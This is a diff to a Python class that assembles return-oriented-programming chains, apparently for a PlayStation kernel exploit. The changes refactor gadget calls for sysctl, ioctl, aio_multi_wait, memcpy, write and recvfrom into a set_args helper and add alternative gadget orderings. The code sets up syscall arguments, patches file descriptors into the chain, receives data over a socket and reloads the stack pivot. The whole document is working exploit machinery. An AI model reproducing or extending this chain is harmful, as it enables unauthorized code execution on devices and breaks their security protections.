@@ -340,22 +340,20 @@ class Rop:
         R8=newlen must be 4 (sizeof(int)). Set via JOP."""
         self.align()
         self.set_r8(4)
-        self.pop_rdi(name_addr); self.pop_rsi(0)
-        self.pop_rdx(0); self.pop_rcx(val_addr)
+        self.set_args(name_addr, 0, 0, val_addr)
         self.call_lk('sysctlbyname')
 
     def sysctl_read(self, mib_addr, miblen, out_addr, lenp_addr):
         """__sysctl(mib, len, out, &outlen, NULL, 0).
         R8/R9 are stale but ignored since newp(RCX)=0."""
         self.align()
-        self.pop_rdi(mib_addr); self.pop_rsi(miblen)
-        self.pop_rdx(out_addr); self.pop_rcx(lenp_addr)
+        self.set_args(mib_addr, miblen, out_addr, lenp_addr)
         self.call_lk('__sysctl')
 
     def ioctl_n(self, fd, request, arg):
         """ioctl(fd, request, arg) via libSceNet PLT — 3 args."""
         self.align()
-        self.pop_rdi(fd); self.pop_rsi(request); self.pop_rdx(arg)
+        self.set_args(fd, request, arg)
         self.call_n(N_PLT_IOCTL)
 
     def aio_multi_wait_mode0(self, ids_addr, nids, states_addr, timeout_addr):
@@ -367,10 +365,7 @@ class Rop:
 
         SYS_AIO_MULTI_WAIT = 0x297
         self.pop_rax(SYS_AIO_MULTI_WAIT)
-        self.pop_rdi(ids_addr)
-        self.pop_rsi(nids)
-        self.pop_rdx(states_addr)
-        self.pop_rcx(0)             # mode = 0 → R10
+        self.set_args(ids_addr, nids, states_addr, 0)
         self.qw(self.LK_base + LK['clean_syscall'])
 
     def halt(self):
@@ -451,16 +446,19 @@ class Rop:
         conn_fd_loc = self.conn_fd_loc
         self.align()
         _mcpy_dst = self.pos() + 8
-        self.pop_rdi(0)
-        self.pop_rsi(conn_fd_loc)
-        self.pop_rdx(8)
+        self.set_args(0, conn_fd_loc, 8)
         self.call_n(N_PLT_MEMCPY)
 
         _tcp_fd = self.target()
         self.pop_rdi(0)
-        buf_slot = self.pos() + 8
-        self.pop_rsi(0)               # → data buffer (caller patches)
-        self.pop_rdx(length)
+        if LC_POP_RDX is None:
+            self.pop_rdx(length)
+            buf_slot = self.pos() + 8
+            self.pop_rsi(0)           # → data buffer (caller patches)
+        else:
+            buf_slot = self.pos() + 8
+            self.pop_rsi(0)           # → data buffer (caller patches)
+            self.pop_rdx(length)
         self.call_lk('write')
 
         self.set(_mcpy_dst, self.addr(_tcp_fd))
@@ -483,9 +481,7 @@ class Rop:
         # memcpy conn_fd → read's fd slot
         self.align()
         mcpy_dst = self.pos() + 8
-        self.pop_rdi(0)
-        self.pop_rsi(conn_fd_loc)
-        self.pop_rdx(8)
+        self.set_args(0, conn_fd_loc, 8)
         self.call_n(N_PLT_MEMCPY)
 
         # recvfrom(conn_fd, dest, size, MSG_WAITALL, NULL, NULL)
@@ -500,9 +496,14 @@ class Rop:
         self.pop_rax(SYS_RECVFROM)
         rd_fd = self.target()
         self.pop_rdi(0)                           # fd (patched by memcpy)
-        rsi_recv = self.pos() + 8
-        self.pop_rsi(0)                           # buf = dest (patched)
-        self.pop_rdx(size)                        # len
+        if LC_POP_RDX is None:
+            self.pop_rdx(size)                    # len
+            rsi_recv = self.pos() + 8
+            self.pop_rsi(0)                       # buf = dest (patched)
+        else:
+            rsi_recv = self.pos() + 8
+            self.pop_rsi(0)                       # buf = dest (patched)
+            self.pop_rdx(size)                    # len
         self.pop_rcx(MSG_WAITALL)                 # flags → R10
         self.qw(self.LK_base + LK['clean_syscall'])
 
@@ -531,9 +532,14 @@ class Rop:
             self.align()
             dest_slots.append(self.pos() + 8)
             self.pop_rdi(0)
-            source_slots.append(self.pos() + 8)
-            self.pop_rsi(0)
-            self.pop_rdx(8)
+            if LC_POP_RDX is None:
+                self.pop_rdx(8)
+                source_slots.append(self.pos() + 8)
+                self.pop_rsi(0)
+            else:
+                source_slots.append(self.pos() + 8)
+                self.pop_rsi(0)
+                self.pop_rdx(8)
             self.call_n(N_PLT_MEMCPY)
 
         recv_slot, pivot_slot = self.reload_loop(
